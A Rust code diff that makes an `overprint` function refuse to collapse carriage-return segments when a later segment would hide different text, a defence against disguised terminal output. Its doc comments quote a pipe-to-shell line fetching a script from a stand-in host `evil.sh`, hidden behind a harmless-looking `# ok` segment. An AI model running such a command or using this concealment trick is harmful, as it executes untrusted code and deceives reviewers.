@@ -374,23 +374,28 @@ pub fn defang_block_for_pipe(text: &str) -> String {
 }
 
 /// One line (no line ending) as a terminal shows it after a program wrote it with carriage
-/// returns: each `\r`-separated segment is written from the first column over the ones before
-/// it, so a shorter segment leaves the end of a longer one visible (`curl evil.sh | sh\r# ok`
-/// shows `# ok evil.sh | sh`, not `# ok`). An empty segment draws nothing. Not defanged.
-pub fn overprint(line: &str) -> String {
+/// returns, each `\r`-separated segment written from the first column over the ones before it,
+/// or `None` when that would hide anything but blanks.
+///
+/// A progress line that redraws over spaces, or over the same text (`Building...` then
+/// `Building... done`), shows as it ended. One that would cover different text is not
+/// overprinted at all: `curl evil.sh | sh\r# ok, nothing to see here` must not read as the
+/// harmless line alone, so the caller shows every segment, each `\r` as `^M`.
+pub fn overprint(line: &str) -> Option<String> {
     if !line.contains('\r') {
-        return line.to_owned();
+        return Some(line.to_owned());
     }
     let mut shown: Vec<char> = Vec::new();
     for segment in line.split('\r') {
         for (column, c) in segment.chars().enumerate() {
             match shown.get_mut(column) {
-                Some(slot) => *slot = c,
+                Some(slot) if *slot == c || slot.is_whitespace() => *slot = c,
+                Some(_) => return None,
                 None => shown.push(c),
             }
         }
     }
-    shown.into_iter().collect()
+    Some(shown.into_iter().collect())
 }
 
 /// Which harmless control characters survive [`escape`].
